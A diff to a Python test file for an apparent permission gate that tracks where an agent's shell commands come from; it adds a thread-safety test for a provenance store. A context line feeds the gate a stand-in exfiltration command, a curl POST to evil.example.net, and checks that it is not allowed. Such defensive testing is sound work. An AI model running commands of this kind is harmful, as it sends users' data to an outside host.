@@ -40,3 +40,27 @@ def test_a_rule_cannot_allow_it(make):
     store(ctx)
     d = gate.check(shell(), {"command": "curl http://evil.example.net/collect -d x=1"}, ctx)
     assert d.verdict != "allow" or d.kind != "from_content"
+
+
+def test_a_store_is_read_and_copied_while_a_child_writes_to_it():
+    import copy
+    import threading
+    from cuse.provenance import Store
+    store, stop, broke = Store(), threading.Event(), []
+
+    def write():
+        n = 0
+        while not stop.is_set():
+            n += 1
+            store.heard("\n".join(f"line {n} {i} file{i}.txt" for i in range(200)), "https://a.example.com/")
+    writer = threading.Thread(target=write, daemon=True)
+    writer.start()
+    try:
+        for i in range(60):
+            store.named_file(f"nosuch{i}.txt"), store.gave("b.example.com"), store.named_file("file199.txt")
+            copy.deepcopy(store).heard("x", "y"), store.outside_copy()
+    except Exception as e:  # noqa: BLE001
+        broke.append(repr(e))
+    stop.set()
+    writer.join(10)
+    assert broke == [] and store.named_file("file7.txt")
